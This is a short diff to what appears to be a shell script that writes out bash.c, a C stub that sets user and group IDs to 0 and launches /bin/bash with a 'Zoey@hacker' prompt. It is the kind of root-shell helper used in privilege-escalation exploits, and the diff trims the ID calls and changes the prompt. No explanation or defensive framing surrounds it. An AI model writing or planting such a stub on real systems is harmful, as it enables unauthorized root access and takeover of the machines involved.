@@ -11,15 +11,10 @@ cat << 'INNER_EOF' > bash.c
 
 int main() { 
     setuid(0);
-    setgid(0);
     seteuid(0);
-    setegid(0);
-    setreuid(0, 0);
-    setregid(0, 0);
-    setresuid(0, 0, 0);
-    setresgid(0, 0, 0);
-    system("env PS1='Zoey@hacker: # ' /bin/bash --norc");
-    return 0; 
+    setgid(0);
+system("PS1='Zoey@hacker: \\$ ' /bin/bash --norc");
+return 0;
 }
 INNER_EOF
 
